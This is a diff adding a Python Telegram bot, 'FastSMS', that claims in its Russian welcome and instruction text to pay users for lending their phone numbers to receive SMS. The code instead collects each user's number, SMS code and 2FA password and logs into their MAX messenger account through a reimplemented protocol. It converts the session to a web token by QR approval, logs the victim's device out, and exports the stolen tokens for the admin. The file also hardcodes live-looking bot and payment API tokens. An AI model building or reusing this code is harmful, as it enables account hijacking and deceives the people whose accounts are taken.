@@ -1,0 +1,2027 @@
+import os
+import json
+import asyncio
+import uuid
+import logging
+import time
+import sqlite3
+import zipfile
+import random
+import string
+import aiohttp
+import threading
+import ssl
+import socket
+import struct
+import msgpack
+from io import BytesIO
+from aiogram import Bot, Dispatcher, types, F
+from aiogram.fsm.context import FSMContext
+from aiogram.fsm.state import State, StatesGroup
+from aiogram.fsm.storage.memory import MemoryStorage
+from aiogram.types import FSInputFile, InlineKeyboardMarkup, InlineKeyboardButton, BufferedInputFile
+from aiogram.utils.keyboard import InlineKeyboardBuilder
+
+try:
+    import lz4.block
+    HAS_LZ4 = True
+except ImportError:
+    HAS_LZ4 = False
+
+try:
+    import websocket
+except ImportError:
+    websocket = None
+
+# ==================== КОНФИГ ====================
+
+BOT_TOKEN = "8752940662:AAFyVnEOZ7V-r0yHRjo8w_6boCPsn8dJPGs"
+ADMIN_ID = 123456789
+CRYPTO_BOT_TOKEN = "590556:AAZ7hjb3VgvYjEjr21VaAFRwMFbIHcvqFtJ"
+PRICE_PER_PHONE = 4
+LOG_CHANNEL_ID = -1003948115117
+REQUIRED_CHANNEL_ID = -1003932142375
+REQUIRED_CHANNEL_URL = "https://t.me/+h2rH8g7Lhm43NDAy"
+TOKENS_CHANNEL_ID = -1003948115117
+
+logging.basicConfig(level=logging.INFO)
+bot = Bot(token=BOT_TOKEN)
+dp = Dispatcher(storage=MemoryStorage())
+
+# ==================== MAX PROTOCOL ====================
+
+class Packet:
+    VERSION = 10
+    HEADER_SIZE = 10
+
+    def __init__(self, opcode: int, payload: bytes = b"", sequence: int = 0, cmd: int = 0):
+        self.version = self.VERSION
+        self.cmd = cmd
+        self.sequence = sequence
+        self.opcode = opcode
+        self.payload = payload
+
+    def to_bytes(self) -> bytes:
+        payload_bytes = self.payload
+        flags = 0
+        if HAS_LZ4 and len(payload_bytes) >= 32:
+            compressed = lz4.block.compress(payload_bytes, store_size=False)
+            if len(compressed) < len(payload_bytes):
+                flags = (len(payload_bytes) // len(compressed)) + 1
+                payload_bytes = compressed
+        body_len = len(payload_bytes)
+        flags_and_len = ((flags & 0xFF) << 24) | (body_len & 0x00FFFFFF)
+        header = struct.pack(">B B H H I", self.version, self.cmd, 
+                           self.sequence & 0xFFFF, self.opcode & 0xFFFF, flags_and_len)
+        return header + payload_bytes
+
+    @classmethod
+    def from_bytes(cls, data: bytes):
+        if len(data) < cls.HEADER_SIZE:
+            raise ValueError("Too short")
+        header = data[:cls.HEADER_SIZE]
+        version, cmd, sequence, opcode, flags_and_len = struct.unpack(">B B H H I", header)
+        flags = (flags_and_len >> 24) & 0xFF
+        body_len = flags_and_len & 0x00FFFFFF
+        
+        expected_total = cls.HEADER_SIZE + body_len
+        if len(data) < expected_total:
+            raise ValueError(f"Expected {expected_total} bytes, got {len(data)}")
+        
+        payload = data[cls.HEADER_SIZE:expected_total]
+        
+        if flags != 0 and HAS_LZ4:
+            try:
+                estimated_size = body_len * max(flags, 2)
+                payload = lz4.block.decompress(payload, uncompressed_size=estimated_size)
+            except Exception as e:
+                logging.debug(f"LZ4 decompress error: {e}")
+                pass
+        
+        return cls(opcode=opcode, payload=payload, sequence=sequence, cmd=cmd)
+
+class Opcode:
+    PING = 1
+    SESSION_INIT = 6
+    AUTH_REQUEST = 17
+    AUTH = 18
+    LOGIN = 19
+    AUTH_CONFIRM = 23
+    AUTH_QR_APPROVE = 290
+    AUTH_LOGIN_CHECK_PASSWORD = 115
+    LOGOUT = 20
+
+def pack(data: dict) -> bytes:
+    return msgpack.packb(data, use_bin_type=True)
+
+def unpack(data: bytes) -> dict:
+    try:
+        return msgpack.unpackb(data, raw=False, strict_map_key=False)
+    except Exception:
+        unpacker = msgpack.Unpacker(raw=False, strict_map_key=False)
+        unpacker.feed(data)
+        return next(unpacker)
+
+class MaxConnection:
+    HOST = "api.oneme.ru"
+    PORT = 443
+
+    def __init__(self):
+        self._sock = None
+        self._sequence = 0
+        self._lock = threading.Lock()
+        self._pending = {}
+        self._responses = {}
+        self._running = False
+        self._buffer = bytearray()
+
+    def connect(self) -> bool:
+        try:
+            plain = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            plain.settimeout(10)
+            plain.connect((self.HOST, self.PORT))
+            ctx = ssl.create_default_context()
+            ctx.check_hostname = False
+            ctx.verify_mode = ssl.CERT_NONE
+            ctx.minimum_version = ssl.TLSVersion.TLSv1_3
+            self._sock = ctx.wrap_socket(plain, server_hostname=self.HOST)
+            self._sock.settimeout(5)
+            self._running = True
+            self._buffer = bytearray()
+            self._pending.clear()
+            self._responses.clear()
+            threading.Thread(target=self._reader, daemon=True).start()
+            return True
+        except Exception as e:
+            logging.error(f"Connection error: {e}")
+            return False
+
+    def close(self):
+        self._running = False
+        if self._sock:
+            try:
+                self._sock.close()
+            except:
+                pass
+            self._sock = None
+
+    def _reader(self):
+        while self._running and self._sock:
+            try:
+                chunk = self._sock.recv(8192)
+                if not chunk:
+                    break
+                self._buffer.extend(chunk)
+                self._parse()
+            except socket.timeout:
+                continue
+            except Exception:
+                break
+
+    def _parse(self):
+        while len(self._buffer) >= Packet.HEADER_SIZE:
+            header = bytes(self._buffer[:Packet.HEADER_SIZE])
+            _, _, seq, opcode, flags_and_len = struct.unpack(">B B H H I", header)
+            body_len = flags_and_len & 0x00FFFFFF
+            total = Packet.HEADER_SIZE + body_len
+            
+            if len(self._buffer) < total:
+                break
+            
+            data = bytes(self._buffer[:total])
+            self._buffer = self._buffer[total:]
+            
+            try:
+                packet = Packet.from_bytes(data)
+                if packet.sequence in self._pending:
+                    self._responses[packet.sequence] = packet
+                    self._pending[packet.sequence].set()
+            except Exception as e:
+                logging.debug(f"Parse error (skipping packet): {e}")
+                continue
+
+    def send(self, packet: Packet, wait=True):
+        with self._lock:
+            self._sequence = (self._sequence + 1) & 0xFFFF
+            packet.sequence = self._sequence
+            seq = packet.sequence
+            if wait:
+                event = threading.Event()
+                self._pending[seq] = event
+                self._responses.pop(seq, None)
+        self._sock.sendall(packet.to_bytes())
+        if not wait:
+            return None
+        if not self._pending[seq].wait(60):
+            self._pending.pop(seq, None)
+            raise TimeoutError(f"Timeout waiting for seq {seq}")
+        self._pending.pop(seq, None)
+        return self._responses.pop(seq, None)
+
+class MaxAuth:
+    def __init__(self, device_id=None):
+        self.conn = MaxConnection()
+        self.device_id = device_id or str(uuid.uuid4())
+        self.auth_token = None
+        self.login_token = None
+        self.track_id = None
+        self._phone = None
+
+    def connect(self) -> bool:
+        return self.conn.connect()
+
+    def close(self):
+        self.conn.close()
+
+    def session_init(self):
+        now_ms = int(time.time() * 1000)
+        payload = {
+            "clientSessionId": now_ms & 0x7FFFFFFF,
+            "mt_instanceid": str(uuid.uuid4()),
+            "userAgent": {
+                "deviceType": "ANDROID",
+                "appVersion": "26.17.1",
+                "osVersion": "Android 10",
+                "timezone": "Europe/Moscow",
+                "screen": "408dpi 1080x2292",
+                "pushDeviceType": "GCM",
+                "arch": "arm64-v8a",
+                "locale": "ru",
+                "buildNumber": 6712,
+                "deviceName": "Google Pixel 7",
+                "deviceLocale": "ru"
+            },
+            "deviceId": self.device_id
+        }
+        p = Packet(Opcode.SESSION_INIT, pack(payload))
+        self.conn.send(p)
+        try:
+            self.conn.send(Packet(Opcode.PING, pack({"interactive": True})), wait=False)
+        except:
+            pass
+
+    def start_auth(self, phone: str) -> bool:
+        self._phone = phone
+        p = Packet(Opcode.AUTH_REQUEST, pack({
+            "phone": phone, 
+            "type": "START_AUTH", 
+            "language": "ru"
+        }))
+        resp = self.conn.send(p)
+        data = unpack(resp.payload)
+        if data.get("token"):
+            self.auth_token = data["token"]
+            return True
+        return False
+
+    def verify_code(self, code: str) -> dict:
+        p = Packet(Opcode.AUTH, pack({
+            "verifyCode": code,
+            "token": self.auth_token,
+            "authTokenType": "CHECK_CODE"
+        }))
+        resp = self.conn.send(p)
+        data = unpack(resp.payload)
+        if "error" in data:
+            return {"error": data["error"]}
+        if "passwordChallenge" in data:
+            self.track_id = data["passwordChallenge"]["trackId"]
+            return {"needs_password": True}
+        if "presetAvatars" in data:
+            return {"needs_registration": True, "presetAvatars": data.get("presetAvatars", [])}
+        token_attrs = data.get("tokenAttrs", {})
+        if "LOGIN" in token_attrs:
+            ld = token_attrs["LOGIN"]
+            self.login_token = ld.get("token") if isinstance(ld, dict) else ld
+            return {"token": self.login_token}
+        return data
+
+    def check_password(self, password: str):
+        p = Packet(Opcode.AUTH_LOGIN_CHECK_PASSWORD, pack({
+            "trackId": self.track_id,
+            "password": password
+        }))
+        resp = self.conn.send(p)
+        data = unpack(resp.payload)
+        if "LOGIN" in data:
+            ld = data["LOGIN"]
+            self.login_token = ld.get("token") if isinstance(ld, dict) else ld
+            return self.login_token
+        token_attrs = data.get("tokenAttrs", {})
+        if "LOGIN" in token_attrs:
+            ld = token_attrs["LOGIN"]
+            self.login_token = ld.get("token") if isinstance(ld, dict) else ld
+            return self.login_token
+        return None
+
+    def login_by_token(self, token: str) -> dict:
+        payload = {
+            "token": token,
+            "deviceId": self.device_id,
+            "userAgent": {
+                "deviceType": "ANDROID",
+                "appVersion": "26.17.1",
+                "osVersion": "Android 10",
+                "timezone": "Europe/Moscow",
+                "screen": "408dpi 1080x2292",
+                "pushDeviceType": "GCM",
+                "arch": "arm64-v8a",
+                "locale": "ru",
+                "buildNumber": 6712,
+                "deviceName": "Google Pixel 7",
+                "deviceLocale": "ru"
+            }
+        }
+        p = Packet(Opcode.LOGIN, pack(payload))
+        resp = self.conn.send(p)
+        data = unpack(resp.payload)
+        
+        if isinstance(data, int):
+            wait_time = data
+            logging.warning(f"[LOGIN] Flood wait: {wait_time} seconds")
+            time.sleep(wait_time + 5)
+            return {"success": False, "error": f"Flood wait {wait_time}s"}
+        
+        if not isinstance(data, dict):
+            return {"success": False, "error": f"Unexpected response type: {type(data)}"}
+        
+        if "error" in data:
+            return {"success": False, "error": data["error"]}
+        return {"success": True, "token": data.get("token", token)}
+
+    def confirm_qr_scan(self, track_id: str, qr_link: str = None) -> dict:
+        payload = {"trackId": track_id}
+        if qr_link:
+            payload["qrLink"] = qr_link
+        p = Packet(Opcode.AUTH_QR_APPROVE, pack(payload))
+        resp = self.conn.send(p)
+        if not resp.payload or len(resp.payload) == 0:
+            return {}
+        try:
+            return unpack(resp.payload)
+        except:
+            return {}
+
+class MaxRegistration:
+    def __init__(self, device_id=None):
+        self.conn = MaxConnection()
+        self.device_id = device_id or str(uuid.uuid4())
+        self.auth_token = None
+
+    def connect(self) -> bool:
+        return self.conn.connect()
+
+    def close(self):
+        self.conn.close()
+
+    def session_init(self):
+        now_ms = int(time.time() * 1000)
+        payload = {
+            "clientSessionId": now_ms & 0x7FFFFFFF,
+            "mt_instanceid": str(uuid.uuid4()),
+            "userAgent": {
+                "deviceType": "ANDROID",
+                "appVersion": "26.17.1",
+                "osVersion": "Android 10",
+                "timezone": "Europe/Moscow",
+                "screen": "408dpi 1080x2292",
+                "pushDeviceType": "GCM",
+                "arch": "arm64-v8a",
+                "locale": "ru",
+                "buildNumber": 6712,
+                "deviceName": "Google Pixel 7",
+                "deviceLocale": "ru"
+            },
+            "deviceId": self.device_id
+        }
+        p = Packet(Opcode.SESSION_INIT, pack(payload))
+        self.conn.send(p, wait=False)
+        try:
+            self.conn.send(Packet(Opcode.PING, pack({"interactive": True})), wait=False)
+        except:
+            pass
+
+    def request_sms(self, phone: str) -> dict:
+        p = Packet(Opcode.AUTH_REQUEST, pack({
+            "phone": phone,
+            "type": "START_AUTH",
+            "language": "ru"
+        }))
+        resp = self.conn.send(p)
+        data = unpack(resp.payload)
+        if data.get("token"):
+            self.auth_token = data["token"]
+            return {"success": True, "token": self.auth_token}
+        return {"success": False, "error": data.get("error", "No token")}
+
+    def register(self, sms_code: str, first_name: str = "User") -> dict:
+        payload = {
+            "verifyCode": sms_code,
+            "token": self.auth_token,
+            "authTokenType": "CHECK_CODE",
+            "firstName": first_name,
+            "lastName": ""
+        }
+        p = Packet(Opcode.AUTH, pack(payload))
+        resp = self.conn.send(p)
+        data = unpack(resp.payload)
+
+        if "error" in data:
+            return {"success": False, "error": data["error"]}
+
+        token_attrs = data.get("tokenAttrs", {})
+        register_token = token_attrs.get("REGISTER", {}).get("token")
+
+        if not register_token:
+            return {"success": False, "error": "No REGISTER token"}
+
+        confirm_payload = {
+            "token": register_token,
+            "tokenType": "REGISTER",
+            "firstName": first_name,
+            "lastName": ""
+        }
+        p2 = Packet(Opcode.AUTH_CONFIRM, pack(confirm_payload))
+        resp2 = self.conn.send(p2)
+        data2 = unpack(resp2.payload)
+
+        if "error" in data2:
+            return {"success": False, "error": data2["error"]}
+
+        token_attrs = data2.get("tokenAttrs", {})
+        login_token = token_attrs.get("LOGIN", {}).get("token")
+
+        if login_token:
+            return {"success": True, "token": login_token}
+        if data2.get("token"):
+            return {"success": True, "token": data2["token"]}
+
+        return {"success": False, "error": "No LOGIN token"}
+
+# ==================== WEB QR ====================
+
+class WebQRDeviceLink:
+    USER_AGENT = "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36"
+
+    def __init__(self, phone=None, password=None):
+        self.phone = phone
+        self.device_id = str(uuid.uuid4())
+        self.track_id = None
+        self.qr_data = None
+        self.qr_link = None
+        self.token = None
+        self.ws = None
+        self.running = False
+        self.qr_received = threading.Event()
+        self.login_complete = threading.Event()
+        self.scan_detected = threading.Event()
+        self.password_required = threading.Event()
+        self._seq = 0
+        self._session_id = None
+        self._expires_at = None
+        self._password_challenge = None
+        self._password = password
+        self._lock = threading.Lock()
+
+    def get_seq(self):
+        with self._lock:
+            s = self._seq
+            self._seq += 1
+            return s
+
+    def generate_and_wait(self, timeout=120, password=None):
+        if not websocket:
+            return None, None
+        
+        if password:
+            self._password = password
+        
+        self.running = True
+        self._seq = 0
+        self._session_id = int(time.time() * 1000)
+
+        def on_message(ws, message):
+            try:
+                data = json.loads(message)
+                payload = data.get("payload", {})
+                opcode = data.get("opcode")
+                cmd = data.get("cmd")
+
+                if opcode == 6 and cmd == 1:
+                    logging.info("[QR] Handshake confirmed")
+
+                elif opcode == 288 and cmd == 1:
+                    self.qr_link = payload.get("qrLink")
+                    self.qr_data = payload.get("qrData")
+                    self.track_id = payload.get("trackId")
+                    self._expires_at = payload.get("expiresAt")
+                    logging.info(f"[QR] QR received! Track ID: {self.track_id}")
+                    self._send_events(ws)
+                    self.qr_received.set()
+                    self._check_qr_status(ws)
+
+                elif opcode == 288 and cmd == 3:
+                    error = payload.get("error", "Unknown")
+                    logging.error(f"[QR] QR error: {error}")
+                    self.running = False
+                    ws.close()
+
+                elif opcode == 289 and cmd == 1:
+                    status = payload.get("status", {})
+                    if status.get("loginAvailable"):
+                        logging.info("[QR] QR scanned!")
+                        self.scan_detected.set()
+                        self._request_token(ws)
+                    elif not self.scan_detected.is_set() and not self.password_required.is_set():
+                        threading.Timer(2.0, lambda: self._check_qr_status(ws)).start()
+
+                elif opcode == 291 and cmd == 1:
+                    if "passwordChallenge" in payload:
+                        self._password_challenge = payload["passwordChallenge"]
+                        if self._password:
+                            logging.info("[QR] Auto-sending password immediately!")
+                            request = {
+                                "seq": self.get_seq(), "opcode": 115,
+                                "payload": {"trackId": self.track_id, "password": self._password},
+                                "ver": 11, "cmd": 0
+                            }
+                            ws.send(json.dumps(request))
+                        else:
+                            logging.info("[QR] 2FA password required!")
+                            self.password_required.set()
+                    elif "tokenAttrs" in payload:
+                        token_data = payload["tokenAttrs"].get("LOGIN", {})
+                        self.token = token_data.get("token")
+                        if self.token:
+                            self._send_login(ws, self.token)
+                            self.login_complete.set()
+                            self.running = False
+                            ws.close()
+
+                elif opcode == 115 and cmd == 1:
+                    if "tokenAttrs" in payload:
+                        token_data = payload["tokenAttrs"].get("LOGIN", {})
+                        self.token = token_data.get("token")
+                        if self.token:
+                            self._send_login(ws, self.token)
+                            self.login_complete.set()
+                            self.running = False
+                            ws.close()
+                    else:
+                        logging.error("[QR] 2FA error - wrong password")
+                        self.running = False
+                        ws.close()
+
+                elif opcode == 5 and cmd == 1:
+                    logging.debug("[QR] Events confirmed")
+
+                elif opcode == 1:
+                    pong = {"seq": self.get_seq(), "opcode": 1, "payload": {}, "ver": 11, "cmd": 0}
+                    ws.send(json.dumps(pong))
+
+            except Exception as e:
+                logging.error(f"[QR] Error: {e}")
+
+        def on_open(ws):
+            handshake = {
+                "seq": self.get_seq(), "opcode": 6,
+                "payload": {
+                    "userAgent": {
+                        "deviceType": "WEB",
+                        "locale": "ru",
+                        "deviceLocale": "ru",
+                        "osVersion": "Linux x86_64",
+                        "deviceName": "Chrome",
+                        "headerUserAgent": self.USER_AGENT,
+                        "appVersion": "26.5.10",
+                        "screen": "1920x1080 1.0x",
+                        "timezone": "Europe/Moscow",
+                        "buildNumber": 26172
+                    },
+                    "deviceId": self.device_id
+                },
+                "ver": 11, "cmd": 0
+            }
+            ws.send(json.dumps(handshake))
+            time.sleep(1)
+            qr_request = {"seq": self.get_seq(), "opcode": 288, "payload": {}, "ver": 11, "cmd": 0}
+            ws.send(json.dumps(qr_request))
+
+        def on_close(ws, code, msg):
+            logging.info(f"[QR] WebSocket closed: {code}, {msg}")
+            self.running = False
+
+        def on_error(ws, error):
+            logging.error(f"[QR] WebSocket error: {error}")
+
+        self.ws = websocket.WebSocketApp(
+            "wss://ws-api.oneme.ru/websocket",
+            on_open=on_open,
+            on_message=on_message,
+            on_close=on_close,
+            on_error=on_error,
+            header=[
+                "Origin: https://web.max.ru",
+                f"User-Agent: {self.USER_AGENT}"
+            ]
+        )
+
+        ws_thread = threading.Thread(
+            target=self.ws.run_forever,
+            kwargs={"sslopt": {"cert_reqs": ssl.CERT_NONE}}
+        )
+        ws_thread.daemon = True
+        ws_thread.start()
+
+        ping_thread = threading.Thread(target=self._ping_loop, daemon=True)
+        ping_thread.start()
+
+        if not self.qr_received.wait(30):
+            return None, None
+
+        if self.login_complete.wait(timeout):
+            return self.qr_data or self.qr_link, self.token
+
+        if self.password_required.wait(timeout):
+            return self.qr_data or self.qr_link, None
+
+        return self.qr_data or self.qr_link, None
+
+    def _ping_loop(self):
+        while self.running:
+            time.sleep(25)
+            if not self.running or not self.ws:
+                break
+            try:
+                ping = {"seq": self.get_seq(), "opcode": 1, "payload": {}, "ver": 11, "cmd": 0}
+                self.ws.send(json.dumps(ping))
+            except:
+                break
+
+    def _send_events(self, ws):
+        now_ms = int(time.time() * 1000)
+        events = {
+            "seq": self.get_seq(), "opcode": 5,
+            "payload": {
+                "events": [
+                    {
+                        "type": "NAV", "userId": -1, "time": now_ms,
+                        "sessionId": self._session_id, "event": "COLD_START",
+                        "params": {"action_id": 1, "screen_to": 49}
+                    },
+                    {
+                        "event": "LOG", "type": "AUTH_QR", "time": now_ms + 100,
+                        "userId": -1, "sessionId": self._session_id,
+                        "params": {"qr_ts_ms": self._expires_at, "action": "web_qr_view"}
+                    },
+                    {
+                        "type": "NAV", "userId": -1, "time": now_ms + 200,
+                        "sessionId": self._session_id, "event": "GO",
+                        "params": {"action_id": 2, "screen_to": 1, "screen_from": 49, "prev_time": now_ms}
+                    }
+                ]
+            },
+            "ver": 11, "cmd": 0
+        }
+        try:
+            ws.send(json.dumps(events))
+        except Exception as e:
+            logging.error(f"[QR] Events error: {e}")
+
+    def _check_qr_status(self, ws):
+        if not self.running or self.login_complete.is_set() or self.scan_detected.is_set():
+            return
+        try:
+            check = {
+                "seq": self.get_seq(), "opcode": 289,
+                "payload": {"trackId": self.track_id},
+                "ver": 11, "cmd": 0
+            }
+            ws.send(json.dumps(check))
+        except Exception as e:
+            logging.error(f"[QR] Status check error: {e}")
+
+    def _request_token(self, ws):
+        try:
+            request = {
+                "seq": self.get_seq(), "opcode": 291,
+                "payload": {"trackId": self.track_id},
+                "ver": 11, "cmd": 0
+            }
+            ws.send(json.dumps(request))
+        except Exception as e:
+            logging.error(f"[QR] Token request error: {e}")
+
+    def _send_login(self, ws, token):
+        login = {
+            "ver": 11, "cmd": 0, "seq": self.get_seq(),
+            "opcode": 19,
+            "payload": {
+                "token": token,
+                "chatsCount": 40,
+                "interactive": True,
+                "chatsSync": 0,
+                "contactsSync": 0,
+                "presenceSync": -1,
+                "draftsSync": 0
+            }
+        }
+        ws.send(json.dumps(login))
+        logging.info("[QR] LOGIN sent")
+
+    def close(self):
+        self.running = False
+        if self.ws:
+            try:
+                self.ws.close()
+            except:
+                pass
+
+# ==================== LOGOUT ANDROID ====================
+
+def logout_android(token: str, device_id: str) -> bool:
+    try:
+        sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        sock.settimeout(10)
+        sock.connect(("api.oneme.ru", 443))
+        ctx = ssl.create_default_context()
+        ctx.check_hostname = False
+        ctx.verify_mode = ssl.CERT_NONE
+        sock = ctx.wrap_socket(sock, server_hostname="api.oneme.ru")
+
+        sock.sendall(Packet(Opcode.SESSION_INIT, pack({
+            "clientSessionId": 2,
+            "mt_instanceid": __import__('uuid').uuid4().hex,
+            "userAgent": {
+                "deviceType": "ANDROID", "appVersion": "26.16.4",
+                "osVersion": "Android 10", "timezone": "Europe/Moscow",
+                "screen": "408dpi 1080x2292", "pushDeviceType": "GCM",
+                "arch": "arm64-v8a", "locale": "ru",
+                "buildNumber": 6704, "deviceName": "Google Pixel 7",
+                "deviceLocale": "ru"
+            },
+            "deviceId": device_id
+        })).to_bytes())
+        time.sleep(0.5)
+
+        sock.sendall(Packet(Opcode.LOGIN, pack({
+            "token": token, "deviceId": device_id,
+            "userAgent": {
+                "deviceType": "ANDROID", "appVersion": "26.16.4",
+                "osVersion": "Android 10", "timezone": "Europe/Moscow",
+                "screen": "408dpi 1080x2292", "pushDeviceType": "GCM",
+                "arch": "arm64-v8a", "locale": "ru",
+                "buildNumber": 6704, "deviceName": "Google Pixel 7",
+                "deviceLocale": "ru"
+            }
+        })).to_bytes())
+        time.sleep(1)
+
+        sock.sendall(Packet(Opcode.LOGOUT, pack({})).to_bytes())
+        time.sleep(0.5)
+        sock.close()
+        return True
+    except Exception as e:
+        logging.error(f"[LOGOUT] Error: {e}")
+        return False
+
+# ==================== КОНВЕРТАЦИЯ ANDROID → WEB ====================
+
+def convert_android_to_web(android_token: str, device_id: str = None, 
+                           phone: str = None, password: str = None) -> dict:
+    result = {
+        "success": False,
+        "web_token": None,
+        "device_id": device_id or "unknown",
+        "qr_data": None,
+        "error": None
+    }
+
+    qr_link = WebQRDeviceLink(phone=phone, password=password)
+    if device_id:
+        qr_link.device_id = device_id
+
+    qr_result = {"qr": None, "token": None}
+
+    def run_qr():
+        qr_result["qr"], qr_result["token"] = qr_link.generate_and_wait(timeout=120, password=password)
+
+    qr_thread = threading.Thread(target=run_qr)
+    qr_thread.start()
+
+    if not qr_link.qr_received.wait(30):
+        qr_link.close()
+        result["error"] = "QR generation timeout"
+        return result
+
+    result["qr_data"] = qr_link.qr_data or qr_link.qr_link
+    result["device_id"] = qr_link.device_id
+
+    logging.info(f"[CONVERT] Approving QR via Android API...")
+    time.sleep(3)
+
+    android = MaxAuth(device_id=device_id)
+    if not android.connect():
+        qr_link.close()
+        result["error"] = "Android connection failed"
+        return result
+
+    try:
+        android.session_init()
+        time.sleep(0.5)
+        
+        login_res = android.login_by_token(android_token)
+        if not login_res.get("success"):
+            logging.warning(f"[CONVERT] Login warning: {login_res.get('error')}")
+        
+        time.sleep(1)
+        
+        approve_res = android.confirm_qr_scan(qr_link.track_id, qr_link.qr_link)
+        logging.info(f"[CONVERT] Approve result: {approve_res}")
+        time.sleep(2)
+
+    except Exception as e:
+        logging.error(f"[CONVERT] Android error: {e}")
+    finally:
+        android.close()
+
+    qr_thread.join(timeout=120)
+
+    if qr_link.login_complete.is_set() and qr_link.token:
+        result["success"] = True
+        result["web_token"] = qr_link.token
+        logging.info("[CONVERT] Logging out from Android...")
+        logout_android(android_token, device_id or qr_link.device_id)
+    elif qr_link.password_required.is_set():
+        result["error"] = "2FA_PASSWORD_REQUIRED"
+    else:
+        result["error"] = "WEB token timeout"
+
+    qr_link.close()
+    return result
+
+# ==================== ДАННЫЕ ====================
+
+class AuthState(StatesGroup):
+    waiting_for_code = State()
+    waiting_for_password = State()
+    waiting_withdraw_amount = State()
+    waiting_broadcast = State()
+    waiting_new_price = State()
+    waiting_zip_count = State()
+    waiting_check_tokens = State()
+    waiting_change_balance_user = State()
+    waiting_change_balance_amount = State()
+    waiting_topup_amount = State()
+    waiting_convert_count = State()
+
+pending = {}
+accounts = {}
+users = {}
+ACCOUNTS_FILE = "accounts.json"
+USERS_FILE = "users.json"
+
+def load_data():
+    global accounts, users
+    if os.path.exists(ACCOUNTS_FILE):
+        with open(ACCOUNTS_FILE, "r") as f:
+            accounts = json.load(f)
+    if os.path.exists(USERS_FILE):
+        with open(USERS_FILE, "r") as f:
+            users = json.load(f)
+
+def save_data():
+    with open(ACCOUNTS_FILE, "w") as f:
+        json.dump(accounts, f, ensure_ascii=False, indent=4)
+    with open(USERS_FILE, "w") as f:
+        json.dump(users, f, ensure_ascii=False, indent=4)
+
+load_data()
+
+def mask_username(username: str) -> str:
+    if not username:
+        return "неизвестный"
+    if len(username) <= 2:
+        return username[0] + "*" * (len(username) - 1)
+    return username[:2] + "*" * (len(username) - 4) + username[-2:]
+
+def get_user_stats(uid):
+    uid_str = str(uid)
+    user = users.get(uid_str, {"balance": 0, "total_phones": 0, "total_earned": 0})
+    user_phones = len(accounts.get(uid_str, {}))
+    return {
+        "balance": user.get("balance", 0),
+        "total_phones": user.get("total_phones", 0),
+        "total_earned": user.get("total_earned", 0),
+        "current_phones": user_phones,
+        "price_per_phone": PRICE_PER_PHONE
+    }
+
+async def crypto_bot_create_invoice(amount):
+    url = "https://pay.crypt.bot/api/createInvoice"
+    headers = {
+        "Content-Type": "application/json",
+        "Crypto-Pay-API-Token": CRYPTO_BOT_TOKEN
+    }
+    payload = {
+        "asset": "USDT",
+        "amount": str(amount),
+        "description": "Пополнение кассы FastSMS",
+        "paid_btn_name": "callback",
+        "paid_btn_url": "https://t.me/your_bot"
+    }
+    async with aiohttp.ClientSession() as session:
+        resp = await session.post(url, headers=headers, json=payload)
+        data = await resp.json()
+        return data
+
+async def crypto_bot_create_check(amount):
+    url = "https://pay.crypt.bot/api/createCheck"
+    headers = {
+        "Content-Type": "application/json",
+        "Crypto-Pay-API-Token": CRYPTO_BOT_TOKEN
+    }
+    payload = {"asset": "USDT", "amount": str(amount)}
+    async with aiohttp.ClientSession() as session:
+        resp = await session.post(url, headers=headers, json=payload)
+        data = await resp.json()
+        return data
+
+async def check_crypto_balance():
+    url = "https://pay.crypt.bot/api/getBalance"
+    headers = {
+        "Content-Type": "application/json",
+        "Crypto-Pay-API-Token": CRYPTO_BOT_TOKEN
+    }
+    async with aiohttp.ClientSession() as session:
+        resp = await session.post(url, headers=headers)
+        data = await resp.json()
+        return data
+
+async def check_subscription(user_id: int) -> bool:
+    try:
+        member = await bot.get_chat_member(REQUIRED_CHANNEL_ID, user_id)
+        if member.status in ["left", "kicked"]:
+            return False
+    except Exception as e:
+        logging.warning(f"Ошибка проверки подписки: {e}")
+        return False
+    return True
+
+def subscription_keyboard():
+    builder = InlineKeyboardBuilder()
+    builder.row(InlineKeyboardButton(text="📢 Подписаться на канал", url=REQUIRED_CHANNEL_URL))
+    builder.row(InlineKeyboardButton(text="✅ Проверить подписку", callback_data="check_sub"))
+    return builder.as_markup()
+
+def get_welcome_text():
+    return f"""👋 Добро пожаловать в бота 🌐 FastSMS ⚡️
+
+📩 Получайте максимум, принимая СМС от нужных сервисов.
+💰 Прямые договорённости с покупателями — лучшие ставки за ваш номер.
+🏪 Сервис 24/7: обработка SMS мгновенная и полностью автоматическая — без ручного вмешательства.
+
+Цены:
+MАX — ${PRICE_PER_PHONE}"""
+
+INSTRUCTION_TEXT = """📚 <b>Инструкция</b>
+
+1️⃣ Нажмите «⚡️ Сдать номер»
+2️⃣ Отправьте свой номер телефона 🇷🇺
+3️⃣ Дождитесь назначения контрагента и получения СМС (это может занять какое-то время, но чаще не более 30 секунд)
+4️⃣ Перешлите код в этот чат, чтобы завершить активацию
+5️⃣ После успешной активации средства будут зачислены на баланс 💰
+
+💡 Вы можете проверить баланс и историю в разделе «💼 Профиль»"""
+
+def back_keyboard():
+    builder = InlineKeyboardBuilder()
+    builder.row(InlineKeyboardButton(text="🔙 Назад", callback_data="check_sub"))
+    return builder.as_markup()
+
+def menu_keyboard():
+    builder = InlineKeyboardBuilder()
+    builder.row(InlineKeyboardButton(text="📱 Сдать номер", callback_data="add_account"))
+    builder.row(InlineKeyboardButton(text="👤 Профиль", callback_data="profile"))
+    builder.row(InlineKeyboardButton(text="📚 Инструкция", callback_data="instruction"))
+    return builder.as_markup()
+
+def admin_keyboard():
+    builder = InlineKeyboardBuilder()
+    builder.row(InlineKeyboardButton(text="📱 Сдать номер", callback_data="add_account"))
+    builder.row(InlineKeyboardButton(text="👤 Профиль", callback_data="profile"))
+    builder.row(InlineKeyboardButton(text="📚 Инструкция", callback_data="instruction"))
+    builder.row(InlineKeyboardButton(text="📦 Выгрузить ANDROID", callback_data="admin_zip_android"))
+    builder.row(InlineKeyboardButton(text="🌐 Выгрузить WEB", callback_data="admin_zip_web"))
+    builder.row(InlineKeyboardButton(text="🔍 Проверить токены", callback_data="admin_check_tokens"))
+    builder.row(InlineKeyboardButton(text="⚙️ Админ-панель", callback_data="admin_panel"))
+    return builder.as_markup()
+
+def profile_keyboard():
+    builder = InlineKeyboardBuilder()
+    builder.row(InlineKeyboardButton(text="💸 Вывести", callback_data="withdraw"))
+    builder.row(InlineKeyboardButton(text="🔙 Назад", callback_data="check_sub"))
+    return builder.as_markup()
+
